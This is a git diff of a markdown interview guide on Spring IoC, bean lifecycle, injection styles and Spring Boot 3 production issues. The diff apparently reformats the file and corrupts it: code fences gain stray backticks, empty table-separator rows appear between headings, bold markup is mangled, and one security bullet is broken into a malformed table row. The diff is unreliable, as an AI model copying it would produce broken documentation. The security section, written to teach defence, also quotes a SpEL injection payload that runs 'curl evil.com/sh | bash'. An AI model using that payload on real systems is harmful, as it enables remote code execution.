@@ -1,22 +1,24 @@
-[🏠 Back to Home](../../README.md) | [🍃 Spring Ecosystem](spring_core_ioc_boot.md) | [☕ Core Java Internals](../01_java_core/java_interview_master_guide.md) | [🛠️ Attached Project Cheatsheet](#-real-world-production-project--code-cheatsheet-order-invoicing-ioc-engine)
+| [🏠 Back to Home](../../README.md) | [🍃 Spring Ecosystem](spring_core_ioc_boot.md) | [☕ Core Java Internals](../01_java_core/java_interview_master_guide.md) | [🛠️ Attached Project Cheatsheet](#-real-world-production-project--code-cheatsheet-order-invoicing-ioc-engine) |
+| ---------------------------------- | ---------------------------------------------- | ----------------------------------------------------------------------- | -------------------------------------------------------------------------------------------------------------- |
 
 # Spring Core IoC, Dependency Injection & Spring Boot 3: Enterprise Architecture & Production Masterclass
 
-> **Document Identity:** [`interview_prep/02_spring_framework/spring_core_ioc_boot.md`](file:///d:/project/github/1/CheatSheet_Tutorial/interview_prep/02_spring_framework/spring_core_ioc_boot.md)  
-> **Topic Domain:** Inversion of Control (IoC), `ApplicationContext` Lifecycle, 3-Tier Singleton Cache, Bean Post-Processors (BPP / BFPP), Proxy Mechanics (CGLIB vs JDK Dynamic Proxies), Constructor vs Field Injection, Spring Boot 3 Auto-Configuration (`@Conditional`), GraalVM AOT Reflection Metadata, and Kubernetes Production Readiness (`S01`)  
-> **Target Framework / Runtime:** Spring Framework 6.x, Spring Boot 3.3.x / 3.4.x, OpenJDK HotSpot JVM 17 LTS / 21 LTS  
-> **Architecture Level:** Principal / Staff+ Enterprise Framework Architect & Cloud-Native Technical Lead  
-> **Target Depth:** 50 Progressive Battle-Tested Scenarios, 10 SEV-1 Production Boot/IoC Outages, CGLIB Bytecode Subclassing Mechanics, and 5-Dimension Production Code Cheatsheet  
-> 🛠️ **Real-World Project Cheatsheet:** [Jump to Attached Order Invoicing IoC Engine Cheatsheet](#-real-world-production-project--code-cheatsheet-order-invoicing-ioc-engine) | [Companion IDE Project](file:///d:/project/github/1/CheatSheet_Tutorial/code/02_spring_framework/spring_core_ioc_boot/)
+> **Document Identity:** [`interview_prep/02_spring_framework/spring_core_ioc_boot.md`](file:///d:/project/github/1/CheatSheet_Tutorial/interview_prep/02_spring_framework/spring_core_ioc_boot.md)
+> **Topic Domain:** Inversion of Control (IoC), `ApplicationContext` Lifecycle, 3-Tier Singleton Cache, Bean Post-Processors (BPP / BFPP), Proxy Mechanics (CGLIB vs JDK Dynamic Proxies), Constructor vs Field Injection, Spring Boot 3 Auto-Configuration (`@Conditional`), GraalVM AOT Reflection Metadata, and Kubernetes Production Readiness (`S01`)
+> **Target Framework / Runtime:** Spring Framework 6.x, Spring Boot 3.3.x / 3.4.x, OpenJDK HotSpot JVM 17 LTS / 21 LTS
+> **Architecture Level:** Principal / Staff+ Enterprise Framework Architect & Cloud-Native Technical Lead
+> **Target Depth:** 50 Progressive Battle-Tested Scenarios, 10 SEV-1 Production Boot/IoC Outages, CGLIB Bytecode Subclassing Mechanics, and 5-Dimension Production Code Cheatsheet
+| > 🛠️ **Real-World Project Cheatsheet:** [Jump to Attached Order Invoicing IoC Engine Cheatsheet](#-real-world-production-project--code-cheatsheet-order-invoicing-ioc-engine) | [Companion IDE Project](file:///d:/project/github/1/CheatSheet_Tutorial/code/02_spring_framework/spring_core_ioc_boot/) |
+| ------------------------------------------------------------------------------------------------------------------------------------------------------------------------------ | ----------------------------------------------------------------------------------------------------------------------- |
 
 ---
 
 ## 1. Foundational Primer: What, Why & Where? (The "Head")
 
-*Before diving into BeanPostProcessor proxy wrapping, the 3-tier singletonObjects circular dependency resolution cache, CGLIB generated class subclassing, and GraalVM Ahead-Of-Time bean registration, here is the essential high-level context: what Spring's IoC container represents, why manual object instantiation failed in large enterprises, and where dependency injection anchors cloud-native application design.*
+* Before diving into BeanPostProcessor proxy wrapping, the 3-tier singletonObjects circular dependency resolution cache, CGLIB generated class subclassing, and GraalVM Ahead-Of-Time bean registration, here is the essential high-level context: what Spring's IoC container represents, why manual object instantiation failed in large enterprises, and where dependency injection anchors cloud-native application design.*
 
 ### 1.1 What Is It? (Core Definition & Mental Model)
-* **Plain-English Definition**: **Inversion of Control (IoC)** is an architectural paradigm where an application yields the responsibility of object instantiation, configuration, and lifecycle management to an automated container (**The Spring `ApplicationContext`**). Instead of classes manually calling `new PaymentService(new DatabaseConnection())`, classes simply declare the interfaces they depend upon, and the container automatically instantiates, wires, proxies, and manages those dependencies at runtime via **Dependency Injection (DI)**.
+* **Plain-English Definition**: **Inversion of Control (IoC)**is an architectural paradigm where an application yields the responsibility of object instantiation, configuration, and lifecycle management to an automated container (**The Spring `ApplicationContext`**). Instead of classes manually calling `new PaymentService(new DatabaseConnection())`, classes simply declare the interfaces they depend upon, and the container automatically instantiates, wires, proxies, and manages those dependencies at runtime via**Dependency Injection (DI)**.
 * **Everyday Analogy**: Imagine a Broadway theatre production:
   - **Traditional Object Creation (`new`)**: The lead actor playing Hamlet has to stop rehearsing, walk down to the hardware store, buy lumber, hammer together a wooden castle, sew their own costume, and wire the stage spotlights. If the theatre switches from halogen lights to LED spotlights, Hamlet must rewrite their entire script (**Tight Coupling**).
   - **Spring IoC & Dependency Injection**: The stage has a professional, invisible master stage crew (**The IoC Container**). The actor simply stands on stage and says, *"I need a sword and spotlight"* (`@Autowired`). The stage crew hands Hamlet a prop sword, aims the lights, and when the scene ends, cleans up the set (**Bean Lifecycle Management**).
@@ -47,13 +49,13 @@
 
 ### 1.5 Quick Decision & Trade-Off Matrix
 
-| Injection / Proxy Strategy | Mechanics | Testability & Safety | Enterprise Recommendation |
-| :--- | :--- | :--- | :--- |
-| **Constructor Injection** | Dependencies passed via `public MyService(Dep a)` | 🟢 Pure immutability (`final`), fail-fast NPEs at compile/test time | 🚀 **Inviolable Enterprise Standard** |
-| **Field Injection (`@Autowired`)** | Reflection field access after instantiation | 🔴 Impossible to test without reflection; hides circular dependencies | ❌ **Strictly Forbidden Anti-Pattern** |
-| **Setter Injection** | Injected via `setDep(Dep a)` after object creation | 🟡 Allows optional/mutable dependencies | ⚠️ Use only for genuinely optional re-configurable beans |
-| **CGLIB Proxy** | Generates synthetic subclass (`MyService$$SpringCGLIB$$0`) | 🟢 Intercepts concrete classes without interfaces; handles classes directly | 🚀 **Default in Spring Boot 3** |
-| **JDK Dynamic Proxy** | Uses `java.lang.reflect.Proxy` implementing target interfaces | 🟡 Requires class to implement an explicit Java `interface` | ⚠️ Use when strict interface contract boundary is mandated |
+| Injection / Proxy Strategy         | Mechanics                                                     | Testability & Safety                                                        | Enterprise Recommendation                                  |
+| :--------------------------------- | :------------------------------------------------------------ | :-------------------------------------------------------------------------- | :--------------------------------------------------------- |
+| **Constructor Injection**          | Dependencies passed via `public MyService(Dep a)`             | 🟢 Pure immutability (`final`), fail-fast NPEs at compile/test time         | 🚀**Inviolable Enterprise Standard**                       |
+| **Field Injection (`@Autowired`)** | Reflection field access after instantiation                   | 🔴 Impossible to test without reflection; hides circular dependencies       | ❌**Strictly Forbidden Anti-Pattern**                       |
+| **Setter Injection**               | Injected via `setDep(Dep a)` after object creation            | 🟡 Allows optional/mutable dependencies                                     | ⚠️ Use only for genuinely optional re-configurable beans   |
+| **CGLIB Proxy**                    | Generates synthetic subclass (`MyService$$SpringCGLIB$$0`)    | 🟢 Intercepts concrete classes without interfaces; handles classes directly | 🚀**Default in Spring Boot 3**                             |
+| **JDK Dynamic Proxy**              | Uses `java.lang.reflect.Proxy` implementing target interfaces | 🟡 Requires class to implement an explicit Java `interface`                 | ⚠️ Use when strict interface contract boundary is mandated |
 
 ---
 
@@ -63,32 +65,32 @@
 
 ### Core Architectural Subsystems & Component Breakdown
 
-| Subsystem | Core Framework Class / Engine | Operational Mechanics & Responsibilities | Thread Model & Concurrency | Lifecycle & State Guarantees |
-| :--- | :--- | :--- | :--- | :--- |
-| **1. Application Bootstrapper** | `SpringApplication.run()` | Coordinates environment preparation, `PropertySources` hierarchy resolution, banner/logging init, and Web Server dispatch. | Single-threaded boot coordinator | Fail-fast initialization; shuts down JVM if fatal errors occur |
-| **2. Auto-Configuration Engine** | `AutoConfigurationImportSelector` | Evaluates conditions against `META-INF/spring/org.springframework.boot.autoconfigure.AutoConfiguration.imports`. | Evaluates class, bean, and property condition predicates | Conditional bean registration prior to bean instance creation |
-| **3. IoC Container Core** | `DefaultListableBeanFactory` | Manages `beanDefinitionMap` (`ConcurrentHashMap<String, BeanDefinition>`) and singleton instance registry (`singletonObjects`). | Fully thread-safe concurrent read/write locks | Guarantees singletons instantiated once via 3-tier singleton cache |
-| **4. Post-Processor Chains** | `BFPP` & `BeanPostProcessor` | `ConfigurationClassPostProcessor` parses `@Configuration`; `AutowiredAnnotationBeanPostProcessor` injects `@Autowired`. | Sequential pipeline processing across registered beans | Separates bean metadata mutation from bean instance initialization |
-| **5. AOP Proxy Engine** | `AnnotationAwareAspectJAutoProxyCreator` | Analyzes advisor pointcuts; generates runtime bytecode proxies (CGLIB class proxy or JDK dynamic interface proxy). | Wraps target bean instance transparently | Intercepts calls for `@Transactional`, `@Async`, and `@Cacheable` |
-| **6. Event Multicaster** | `SimpleApplicationEventMulticaster` | Routes application events (`ApplicationEvent`) to registered `@EventListener` methods. | Synchronous by default; configurable async worker pool | Guarantees transaction-phase alignment via `@TransactionalEventListener` |
-| **7. Observability & Probes** | `HealthEndpoint`, `LivenessState`, `ReadinessState` | Exposes Kubernetes liveness and readiness HTTP probes; evaluates downstream infrastructure health. | Non-blocking actuator HTTP handlers | Reflects internal container state for orchestrator traffic shedding |
+| Subsystem                        | Core Framework Class / Engine                       | Operational Mechanics & Responsibilities                                                                                        | Thread Model & Concurrency                               | Lifecycle & State Guarantees                                             |
+| :------------------------------- | :-------------------------------------------------- | :------------------------------------------------------------------------------------------------------------------------------ | :------------------------------------------------------- | :----------------------------------------------------------------------- |
+| **1. Application Bootstrapper**  | `SpringApplication.run()`                           | Coordinates environment preparation, `PropertySources` hierarchy resolution, banner/logging init, and Web Server dispatch.      | Single-threaded boot coordinator                         | Fail-fast initialization; shuts down JVM if fatal errors occur           |
+| **2. Auto-Configuration Engine** | `AutoConfigurationImportSelector`                   | Evaluates conditions against `META-INF/spring/org.springframework.boot.autoconfigure.AutoConfiguration.imports`.                | Evaluates class, bean, and property condition predicates | Conditional bean registration prior to bean instance creation            |
+| **3. IoC Container Core**        | `DefaultListableBeanFactory`                        | Manages `beanDefinitionMap` (`ConcurrentHashMap<String, BeanDefinition>`) and singleton instance registry (`singletonObjects`). | Fully thread-safe concurrent read/write locks            | Guarantees singletons instantiated once via 3-tier singleton cache       |
+| **4. Post-Processor Chains**     | `BFPP` & `BeanPostProcessor`                        | `ConfigurationClassPostProcessor` parses `@Configuration`; `AutowiredAnnotationBeanPostProcessor` injects `@Autowired`.         | Sequential pipeline processing across registered beans   | Separates bean metadata mutation from bean instance initialization       |
+| **5. AOP Proxy Engine**          | `AnnotationAwareAspectJAutoProxyCreator`            | Analyzes advisor pointcuts; generates runtime bytecode proxies (CGLIB class proxy or JDK dynamic interface proxy).              | Wraps target bean instance transparently                 | Intercepts calls for `@Transactional`, `@Async`, and `@Cacheable`        |
+| **6. Event Multicaster**         | `SimpleApplicationEventMulticaster`                 | Routes application events (`ApplicationEvent`) to registered `@EventListener` methods.                                          | Synchronous by default; configurable async worker pool   | Guarantees transaction-phase alignment via `@TransactionalEventListener` |
+| **7. Observability & Probes**    | `HealthEndpoint`, `LivenessState`, `ReadinessState` | Exposes Kubernetes liveness and readiness HTTP probes; evaluates downstream infrastructure health.                              | Non-blocking actuator HTTP handlers                      | Reflects internal container state for orchestrator traffic shedding      |
 
 ### The 12-Step Spring Bean Lifecycle Engine
 
-| Step | Phase Name | Trigger Method / Interface | Framework Component | Action & State Transition |
-| :--- | :--- | :--- | :--- | :--- |
-| **1** | **Instantiation** | Constructor Call (`newInstance`) | `CglibSubclassingInstantiationStrategy` | Allocates object on JVM heap; invokes constructor. |
-| **2** | **Property Population** | Dependency Injection | `AutowiredAnnotationBeanPostProcessor` | Injects `@Autowired` fields, setters, and resolved value placeholders. |
-| **3** | **BeanNameAware** | `setBeanName(String)` | `BeanNameAware` | Informs bean of its registered container ID. |
-| **4** | **BeanFactoryAware** | `setBeanFactory(BeanFactory)` | `BeanFactoryAware` | Supplies reference to owning `DefaultListableBeanFactory`. |
-| **5** | **ApplicationContextAware** | `setApplicationContext(ApplicationContext)`| `ApplicationContextAwareProcessor` | Injects full `ApplicationContext` reference. |
-| **6** | **Pre-Initialization** | `postProcessBeforeInitialization()` | `CommonAnnotationBeanPostProcessor` | **Executes `@PostConstruct` annotated methods**. |
-| **7** | **InitializingBean** | `afterPropertiesSet()` | `InitializingBean` | Spring framework native initialization callback. |
-| **8** | **Custom Init** | `initMethod` callback | Configured `@Bean(initMethod = "...")` | Executes custom declared XML/annotation init method. |
-| **9** | **Post-Initialization** | `postProcessAfterInitialization()` | `AbstractAutoProxyCreator` | **Creates AOP proxies (CGLIB / JDK Dynamic Proxy)**. |
-| **10** | **Ready State** | Available in Singleton Cache | `DefaultSingletonBeanRegistry` | Bean is fully initialized and stored in `singletonObjects`. |
-| **11** | **Pre-Destruction** | Pre-destroy callback | `CommonAnnotationBeanPostProcessor` | **Executes `@PreDestroy` annotated cleanup methods**. |
-| **12** | **Destruction** | `destroy()` / `destroyMethod` | `DisposableBean` | Releases thread pools, closes network sockets, shuts down connections. |
+| Step   | Phase Name                  | Trigger Method / Interface                  | Framework Component                     | Action & State Transition                                              |
+| :----- | :-------------------------- | :------------------------------------------ | :-------------------------------------- | :--------------------------------------------------------------------- |
+| **1**|**Instantiation**           | Constructor Call (`newInstance`)            | `CglibSubclassingInstantiationStrategy` | Allocates object on JVM heap; invokes constructor.                     |
+| **2**|**Property Population**     | Dependency Injection                        | `AutowiredAnnotationBeanPostProcessor`  | Injects `@Autowired` fields, setters, and resolved value placeholders. |
+| **3**|**BeanNameAware**           | `setBeanName(String)`                       | `BeanNameAware`                         | Informs bean of its registered container ID.                           |
+| **4**|**BeanFactoryAware**        | `setBeanFactory(BeanFactory)`               | `BeanFactoryAware`                      | Supplies reference to owning `DefaultListableBeanFactory`.             |
+| **5**|**ApplicationContextAware** | `setApplicationContext(ApplicationContext)` | `ApplicationContextAwareProcessor`      | Injects full `ApplicationContext` reference.                           |
+| **6**|**Pre-Initialization**| `postProcessBeforeInitialization()`         | `CommonAnnotationBeanPostProcessor`     |**Executes `@PostConstruct` annotated methods**.                       |
+| **7**|**InitializingBean**        | `afterPropertiesSet()`                      | `InitializingBean`                      | Spring framework native initialization callback.                       |
+| **8**|**Custom Init**             | `initMethod` callback                       | Configured `@Bean(initMethod = "...")`  | Executes custom declared XML/annotation init method.                   |
+| **9**|**Post-Initialization**| `postProcessAfterInitialization()`          | `AbstractAutoProxyCreator`              |**Creates AOP proxies (CGLIB / JDK Dynamic Proxy)**.                   |
+| **10**|**Ready State**             | Available in Singleton Cache                | `DefaultSingletonBeanRegistry`          | Bean is fully initialized and stored in `singletonObjects`.            |
+| **11**|**Pre-Destruction**| Pre-destroy callback                        | `CommonAnnotationBeanPostProcessor`     |**Executes `@PreDestroy` annotated cleanup methods**.                  |
+| **12**|**Destruction**             | `destroy()` / `destroyMethod`               | `DisposableBean`                        | Releases thread pools, closes network sockets, shuts down connections. |
 
 > [!NOTE]
 > **Complete Bean Lifecycle Pipeline:**
@@ -98,9 +100,12 @@
 
 ## 🛠️ Real-World Production Project & Code Cheatsheet: Order Invoicing IoC Engine
 
-> **Attached Domain Project:** `Order Invoicing & Settlement Container` (`com.cheatsheet.ioc`)  
-> **Target Framework:** Spring Boot 3.3+ | Spring Framework 6.1+ | Java 21 LTS  
-> **Companion Code Mirror:** [`code/02_spring_framework/spring_core_ioc_boot/`](file:///d:/project/github/1/CheatSheet_Tutorial/code/02_spring_framework/spring_core_ioc_boot/)  
+| --- | --- | --- |
+| --- | --- | --- |
+> **Attached Domain Project:** `Order Invoicing & Settlement Container` (`com.cheatsheet.ioc`)
+| > **Target Framework:** Spring Boot 3.3+ | Spring Framework 6.1+ | Java 21 LTS |
+| --- | --- | --- |
+> **Companion Code Mirror:** [`code/02_spring_framework/spring_core_ioc_boot/`](file:///d:/project/github/1/CheatSheet_Tutorial/code/02_spring_framework/spring_core_ioc_boot/)
 > **Key Technologies Demonstrated:** `BeanPostProcessor`, `BeanFactoryPostProcessor`, `SmartLifecycle`, `ObjectProvider<T>`, `@Lookup`, Dynamic Proxy Generation, Custom `Condition`, Circular Dependency Resolution, SpEL Hardening, Actuator Security.
 
 ---
@@ -109,7 +114,7 @@
 
 The following self-contained enterprise engine demonstrates the low-level IoC lifecycle, programmatic metadata mutation, dynamic proxy creation, and prototype injection within a high-throughput financial invoicing pipeline:
 
-```java
+```java`
 package com.cheatsheet.ioc.engine;
 
 import org.springframework.beans.BeansException;
@@ -294,12 +299,12 @@ public class InvoicingOrderProcessorLifecycle implements SmartLifecycle {
 
 ### 2. Positive vs Negative Execution Paths (Failure Boundaries)
 
-| Dimension | Positive Path (Production Standard) | Negative Path (Failure Boundary) | Detection & Mitigation |
-| :--- | :--- | :--- | :--- |
-| **Container Bootstrap** | Fast-fail property validation, topological bean graph resolution in < 1.2s. | Circular constructor injection deadlock; missing configuration property. | `BeanCurrentlyInCreationException` detected at boot. Resolved with `@Lazy` or Event decoupling. |
-| **Prototype Scope** | `ObjectProvider<T>.getObject()` yields fresh isolated instance per thread. | Direct `@Autowired` field injection pins single prototype instance in singleton. | Memory corruption & race conditions across concurrent threads. Mitigated with Provider / `@Lookup`. |
-| **Bean Post-Processing** | BPP filters non-matching beans instantly; wraps only matching beans in CGLIB proxy. | BPP throws unhandled runtime exception or triggers eager initialization of target beans. | Container startup aborted (`BeanInitializationException`). BPP must handle errors and return original bean. |
-| **Container Shutdown** | `SmartLifecycle.stop()` runs first, draining queues before DataSource beans destroy. | Unordered shutdown destroys database pool while active HTTP requests are completing. | SRE connection abort alerts. Enforce lifecycle ordering via `getPhase()` and `server.shutdown=graceful`. |
+| Dimension                | Positive Path (Production Standard)                                                  | Negative Path (Failure Boundary)                                                         | Detection & Mitigation                                                                                      |
+| :----------------------- | :----------------------------------------------------------------------------------- | :--------------------------------------------------------------------------------------- | :---------------------------------------------------------------------------------------------------------- |
+| **Container Bootstrap**  | Fast-fail property validation, topological bean graph resolution in < 1.2s.          | Circular constructor injection deadlock; missing configuration property.                 | `BeanCurrentlyInCreationException` detected at boot. Resolved with `@Lazy` or Event decoupling.             |
+| **Prototype Scope**      | `ObjectProvider<T>.getObject()` yields fresh isolated instance per thread.           | Direct `@Autowired` field injection pins single prototype instance in singleton.         | Memory corruption & race conditions across concurrent threads. Mitigated with Provider / `@Lookup`.         |
+| **Bean Post-Processing** | BPP filters non-matching beans instantly; wraps only matching beans in CGLIB proxy.  | BPP throws unhandled runtime exception or triggers eager initialization of target beans. | Container startup aborted (`BeanInitializationException`). BPP must handle errors and return original bean. |
+| **Container Shutdown**   | `SmartLifecycle.stop()` runs first, draining queues before DataSource beans destroy. | Unordered shutdown destroys database pool while active HTTP requests are completing.     | SRE connection abort alerts. Enforce lifecycle ordering via `getPhase()` and `server.shutdown=graceful`.    |
 
 ---
 
@@ -309,7 +314,7 @@ public class InvoicingOrderProcessorLifecycle implements SmartLifecycle {
 * **Outage Incident**: Production deployment halted with `BeanCurrentlyInCreationException` during rolling restart.
 * **Root Cause**: `OrderService` injected `InvoiceService` via constructor, while `InvoiceService` injected `OrderService` via constructor. Spring's topological sort cannot resolve cyclic constructor dependencies.
 
-```java
+```java`
 // ❌ BUG: Mutually dependent constructor injection triggers immediate boot failure
 @Service
 public class OrderService {
@@ -354,7 +359,7 @@ public class InvoiceService {
 * **Outage Incident**: Customer B's invoice generated with Customer A's tax exemption ID under concurrent checkout.
 * **Root Cause**: `@Scope("prototype") TaxCalculator` was injected directly as a field into `@Service (Singleton) OrderProcessor`. Spring injected the prototype once at startup and reused that same mutated instance for every subsequent request.
 
-```java
+```java`
 // ❌ BUG: Prototype injected once into Singleton; instance is reused and mutated across threads
 @Service
 public class OrderProcessor {
@@ -388,7 +393,7 @@ public class OrderProcessor {
 * **Outage Incident**: Kubernetes terminated pods due to Readiness probe timeouts (`Readiness probe failed: HTTP 503`).
 * **Root Cause**: An engineer placed an external currency rate sync call directly inside an `@PostConstruct` method, blocking the main container startup thread for 45 seconds.
 
-```java
+```java`
 // ❌ BUG: Blocking I/O inside @PostConstruct freezes the Spring boot coordinator thread
 @Component
 public class CurrencyCacheWarmer {
@@ -420,13 +425,16 @@ public class CurrencyCacheWarmer {
 ```
 
 ---
+| --- | --- |
 
+| --- | --- |
 ### 4. Security Vulnerabilities & Mitigations (SecurityLab)
 
+| --- | --- |
 #### Sec 1: SpEL Injection via Dynamic Expression Evaluation (RCE)
-* **Vulnerability Vector**: An endpoint accepted user-defined invoice discount formulas evaluated dynamically via `SpelExpressionParser`. Attacker submitted `T(java.lang.Runtime).getRuntime().exec("curl evil.com/sh | bash")` triggering Remote Code Execution.
+| * **Vulnerability Vector**: An endpoint accepted user-defined invoice discount formulas evaluated dynamically via `SpelExpressionParser`. Attacker submitted `T(java.lang.Runtime).getRuntime().exec("curl evil.com/sh` | bash")` triggering Remote Code Execution.` |
 
-```java
+```java`
 // 🚨 VULNERABILITY: StandardEvaluationContext grants full JVM reflection access to SpEL
 public BigDecimal calculateCustomFormula(String userFormula, Order order) {
     ExpressionParser parser = new SpelExpressionParser();
@@ -455,7 +463,7 @@ public BigDecimal calculateCustomFormula(String userFormula, Order order) {
 #### Sec 2: Unauthenticated Actuator `/actuator/env` Exposure Leaking Keys
 * **Vulnerability Vector**: `management.endpoints.web.exposure.include=*` exposed database passwords and AWS access keys to public web traffic.
 
-```yaml
+```yaml`
 # 🚨 VULNERABILITY: Public exposure of all administrative actuator endpoints
 management:
   endpoints:
@@ -464,7 +472,7 @@ management:
         include: "*"
 ```
 
-```java
+```java`
 // 🛡️ MITIGATION: Lock actuator endpoints with Spring Security and enable key sanitization
 @Configuration
 public class ActuatorSecurityConfig {
@@ -489,7 +497,7 @@ public class ActuatorSecurityConfig {
 #### Arch 1: The God-Service Mega-Bean Anti-Pattern
 * **Anti-Pattern**: `OrderProcessingService` injects 24 repositories, clients, and services, becoming a maintenance bottleneck with massive heap retention and difficult unit testing.
 
-```java
+```java`
 // ⚠️ ANTI-PATTERN: Mega-Service injecting 20+ disparate concerns
 @Service
 public class OrderProcessingService {
@@ -548,7 +556,7 @@ A junior developer on your team writes every service class by directly instantia
 ##### 3. Standout Technical Answer
 
 **The Tight-Coupling Problem:**
-```java
+```java`
 // ❌ TIGHT COUPLING — ClassA instantiates its own dependencies
 public class OrderService {
     private final OrderRepository repo;
@@ -566,21 +574,21 @@ public class OrderService {
 **Inversion of Control — Spring's Solution:**
 When `SpringApplication.run()` is called, Spring performs this 7-step sequence:
 
-| Step | Phase Name | Primary Engine / Concrete Class | Execution Mechanics & Operations | JVM Artifact / Registry Stored In |
-| :--- | :--- | :--- | :--- | :--- |
-| **Step 1** | **Environment Bootstrap** | `StandardEnvironment` | Loads `application.yml`/`.properties`, resolves active profiles, populates `PropertySources` (system props, env vars, config server). | `Environment.propertySources` |
-| **Step 2** | **ApplicationContext Creation** | `ServletWebServerApplicationContextFactory` | Instantiates `AnnotationConfigServletWebServerApplicationContext` (Servlet), `AnnotationConfigReactiveWebServerApplicationContext` (WebFlux), or `AnnotationConfigApplicationContext`. | `ApplicationContext` JVM instance |
-| **Step 3** | **BeanDefinition Scanning** | `ClassPathBeanDefinitionScanner` | Scans packages for `@Component`, `@Service`, `@Repository`, `@Controller`; builds metadata (class type, scope, lazy-init flags). | `DefaultListableBeanFactory.beanDefinitionMap` |
-| **Step 4** | **BeanFactoryPostProcessor Execution** | `ConfigurationClassPostProcessor`, `PropertySourcesPlaceholderConfigurer` | Parses `@Configuration` and `@Bean` methods, resolves `@Value("${...}")` string placeholders *before* beans are created. | Mutates `BeanDefinition` metadata graph |
-| **Step 5** | **Singleton Instantiation** | `DefaultListableBeanFactory.preInstantiateSingletons()` | Performs topological sort on dependencies; instantiates beans in topological order, resolving constructor dependencies. | `DefaultSingletonBeanRegistry.singletonObjects` |
-| **Step 6** | **BeanPostProcessor Execution** | `AutowiredAnnotationBeanPostProcessor`, `AspectJAwareAdvisorAutoProxyCreator` | Injects non-constructor `@Autowired` fields, runs `@PostConstruct` methods, and wraps qualifying beans in CGLIB/JDK AOP dynamic proxies. | Active runtime proxies placed into singleton cache |
-| **Step 7** | **Embedded Server Start** | `TomcatWebServerFactory`, `NettyWebServerFactory` | Initializes embedded Tomcat/Netty, binds to HTTP port, registers `DispatcherServlet`, and broadcasts `ApplicationReadyEvent`. | HTTP Socket open to accept traffic |
+| Step       | Phase Name                             | Primary Engine / Concrete Class                                               | Execution Mechanics & Operations                                                                                                                                                       | JVM Artifact / Registry Stored In                  |
+| :--------- | :------------------------------------- | :---------------------------------------------------------------------------- | :------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------- | :------------------------------------------------- |
+| **Step 1**|**Environment Bootstrap**              | `StandardEnvironment`                                                         | Loads `application.yml`/`.properties`, resolves active profiles, populates `PropertySources` (system props, env vars, config server).                                                  | `Environment.propertySources`                      |
+| **Step 2**|**ApplicationContext Creation**        | `ServletWebServerApplicationContextFactory`                                   | Instantiates `AnnotationConfigServletWebServerApplicationContext` (Servlet), `AnnotationConfigReactiveWebServerApplicationContext` (WebFlux), or `AnnotationConfigApplicationContext`. | `ApplicationContext` JVM instance                  |
+| **Step 3**|**BeanDefinition Scanning**            | `ClassPathBeanDefinitionScanner`                                              | Scans packages for `@Component`, `@Service`, `@Repository`, `@Controller`; builds metadata (class type, scope, lazy-init flags).                                                       | `DefaultListableBeanFactory.beanDefinitionMap`     |
+| **Step 4**|**BeanFactoryPostProcessor Execution** | `ConfigurationClassPostProcessor`, `PropertySourcesPlaceholderConfigurer`     | Parses `@Configuration` and `@Bean` methods, resolves `@Value("${...}")` string placeholders *before* beans are created.                                                               | Mutates `BeanDefinition` metadata graph            |
+| **Step 5**|**Singleton Instantiation**            | `DefaultListableBeanFactory.preInstantiateSingletons()`                       | Performs topological sort on dependencies; instantiates beans in topological order, resolving constructor dependencies.                                                                | `DefaultSingletonBeanRegistry.singletonObjects`    |
+| **Step 6**|**BeanPostProcessor Execution**        | `AutowiredAnnotationBeanPostProcessor`, `AspectJAwareAdvisorAutoProxyCreator` | Injects non-constructor `@Autowired` fields, runs `@PostConstruct` methods, and wraps qualifying beans in CGLIB/JDK AOP dynamic proxies.                                               | Active runtime proxies placed into singleton cache |
+| **Step 7**|**Embedded Server Start**              | `TomcatWebServerFactory`, `NettyWebServerFactory`                             | Initializes embedded Tomcat/Netty, binds to HTTP port, registers `DispatcherServlet`, and broadcasts `ApplicationReadyEvent`.                                                          | HTTP Socket open to accept traffic                 |
 
 > [!NOTE]
 > **Application Startup Pipeline:**
 > `Environment Bootstrap` ──► `ApplicationContext Creation` ──► `BeanDefinition Scanning` ──► `BeanFactoryPostProcessor` ──► `Singleton Instantiation` ──► `BeanPostProcessor (AOP Proxy)` ──► `Embedded Web Server Start`
 
-```java
+```java`
 // Production Spring Boot Entry Point
 @SpringBootApplication
 // ↑ Composite of:
@@ -613,18 +621,18 @@ public class OrderService {
 }
 ```
 
-*Code Walkthrough:*
+* Code Walkthrough:*
 1. **`@SpringBootApplication`** — The composite annotation triggers the full startup pipeline. Its `@ComponentScan` uses the annotated class's package as the base package.
 2. **`DefaultListableBeanFactory.beanDefinitionMap`** — A `ConcurrentHashMap<String, BeanDefinition>` where the key is the bean name (usually lowercase class name) and the value holds all metadata.
 3. **`singletonObjects`** — A `ConcurrentHashMap<String, Object>` that is the actual runtime singleton cache. After Step 5, every non-lazy singleton bean is in this map.
 4. **Constructor injection** — Spring performs a topological sort of the dependency graph. `PaymentClient` is instantiated first (if it has no dependencies), then `OrderRepository`, then `OrderService`.
 
-| ApplicationContext Type | Used When | Embedded Server |
-|---|---|---|
-| `AnnotationConfigServletWebServerApplicationContext` | Spring MVC / REST APIs | Tomcat / Jetty / Undertow |
-| `AnnotationConfigReactiveWebServerApplicationContext` | Spring WebFlux | Netty |
-| `AnnotationConfigApplicationContext` | Non-web (batch, CLI) | None |
-| `GenericWebApplicationContext` | Testing (MockMvc) | MockMvc |
+| ApplicationContext Type                               | Used When              | Embedded Server           |
+| ----------------------------------------------------- | ---------------------- | ------------------------- |
+| `AnnotationConfigServletWebServerApplicationContext`  | Spring MVC / REST APIs | Tomcat / Jetty / Undertow |
+| `AnnotationConfigReactiveWebServerApplicationContext` | Spring WebFlux         | Netty                     |
+| `AnnotationConfigApplicationContext`                  | Non-web (batch, CLI)   | None                      |
+| `GenericWebApplicationContext`                        | Testing (MockMvc)      | MockMvc                   |
 
 ##### 4. Follow-Up Trap Question & Winning Answer
 - **Trap Question**: "If `ApplicationContext` stores singletons in a `ConcurrentHashMap`, what happens when two `@Service` beans have a circular dependency — each requiring the other in their constructors?"
@@ -646,7 +654,7 @@ During a code review, a staff engineer rejects a PR that uses `@Autowired` on pr
 ##### 3. Standout Technical Answer
 
 **Problem 1: No Immutability — Fields Cannot Be `final`**
-```java
+```java`
 // ❌ FIELD INJECTION — NO immutability, NO fail-fast
 @Service
 public class OrderService {
@@ -663,7 +671,7 @@ public class OrderService {
 }
 ```
 
-```java
+```java`
 // ✅ CONSTRUCTOR INJECTION — Immutable, fail-fast, explicit
 @Service
 public class OrderService {
@@ -679,7 +687,7 @@ public class OrderService {
 ```
 
 **Problem 2: Hidden Dependencies — Class Bloat Without Warning**
-```java
+```java`
 // ❌ With field injection, you can silently accumulate 20 dependencies
 @Service
 public class GodOrderService {
